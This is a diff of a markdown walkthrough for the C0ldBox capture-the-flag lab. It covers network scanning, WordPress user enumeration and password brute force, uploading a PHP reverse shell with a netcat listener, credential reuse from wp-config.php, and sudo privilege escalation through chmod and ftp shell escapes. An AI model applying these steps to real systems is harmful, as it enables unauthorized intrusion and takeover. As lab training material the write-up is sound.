@@ -1,13 +1,16 @@
 # C0ldBox Lab
 ---
 Lets start from scanning
+```bash
 `sudo netdiscover -r 192.168.0.0/24`
+```
 
 <img width="863" height="524" alt="image" src="https://github.com/user-attachments/assets/11acb3b2-e018-45e7-8d86-48a5e3600a94" />
 
 Lets scan our target aggressively using -A and all ports -p-
+```bash
 `nmap -A -p- 192.168.0.15`
-
+```
 <img width="686" height="469" alt="image" src="https://github.com/user-attachments/assets/a44f0540-0e9d-4a45-8a13-3a0da28fbe8a" />
 
 Here we got 2 ports opened
@@ -19,8 +22,9 @@ Lets enter the site
 
 And immediately we can see that site powered by wordpress which can push us to scan it using some tools, for example wpscan and gobuster
 Lets begin with the brute some directories
+```bash
 gobuster dir -u http://192.168.0.15/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
-
+```
 <img width="907" height="543" alt="image" src="https://github.com/user-attachments/assets/077d69e7-1458-4294-bc46-aaf15b8f8be7" />
 
 We can see /hidden/ directory and wp-admin which is default directory on wordpress, lets open up /hidden/ and check whats inside of it
@@ -29,13 +33,16 @@ We can see /hidden/ directory and wp-admin which is default directory on wordpre
 
 I can assume that we have hugo as a username here and 2 other users
 Scan our target using wpscan
+```bash
 wpscan --url http://192.168.0.15/ -e
-
+```
 <img width="1075" height="540" alt="image" src="https://github.com/user-attachments/assets/a2e3eeb9-17c2-4794-8efc-2f553e934b14" />
 
 As we can see there is 3 users identified
 Lets brute our c0ldd using the same wpscan tool
+```bash
 wpscan --url http://192.168.0.15/ -U c0ldd -P /usr/share/wordlists/rockyou.txt
+```
 
 <img width="891" height="445" alt="image" src="https://github.com/user-attachments/assets/24e71d53-e01e-4f22-a3ad-43025a144519" />
 As we can see here is our admin account creds, lets use them to enter wordpress admin panel
@@ -59,8 +66,9 @@ https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell
 
 From here we need to change the port and ip to our's
 In my case ill use netcat as a listener
+```bash
 nc -lnvp 3333
-
+```
 <img width="1096" height="552" alt="image" src="https://github.com/user-attachments/assets/52d0c338-0576-4658-99e9-1c7f4a4c9dce" />
 
 Then modify the rev shell
@@ -70,8 +78,9 @@ Then modify the rev shell
 <img width="1086" height="550" alt="image" src="https://github.com/user-attachments/assets/44aa9dd9-caf3-4368-a1dd-7975eb2c3a08" />
 
 We got our shell, lets upgrade our shell
+```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-
+```
 <img width="1086" height="549" alt="image" src="https://github.com/user-attachments/assets/76f71537-26b7-4801-9c77-19643deed53a" />
 
 It gives us more flexibility
@@ -84,8 +93,9 @@ Lets analyze the wp-config.php
 <img width="1087" height="545" alt="image" src="https://github.com/user-attachments/assets/47d0a532-a55f-47e1-9406-cabc5b6a6c3a" />
 
 here we got a c0ldd password, but for the MySQL, maybe hes not well educated and hes using this password everywhere, lets try to su in it
-`su c0ldd`
-
+```
+su c0ldd
+```
 <img width="1094" height="552" alt="image" src="https://github.com/user-attachments/assets/8f2cfc85-2d33-4815-ac3f-8b1fab584768" />
 
 Yes he is
@@ -109,9 +119,10 @@ As we can see, we can use vim, chmod, ftp as a sudo
 you can use that site:
 https://gtfobins.org/gtfobins
 lets start with chmod 
+```
 LFILE=root
 sudo chmod 6777 $LFILE
-
+```
 <img width="1085" height="545" alt="image" src="https://github.com/user-attachments/assets/6b9864d6-a038-4e8d-bd09-5c800e131c75" />
 
 and here we got access to root folder
@@ -120,9 +131,10 @@ Second one will be ftp
 <img width="978" height="377" alt="image" src="https://github.com/user-attachments/assets/8e964384-ad9d-4cba-8956-c908d29110f0" />
 
 so lets use
+```
 sudo ftp
 !/bin/sh
-
+```
 <img width="433" height="175" alt="image" src="https://github.com/user-attachments/assets/4815bda1-f6e6-4a67-a8d6-2fc23c638ccd" />
 
 and the last one is vim
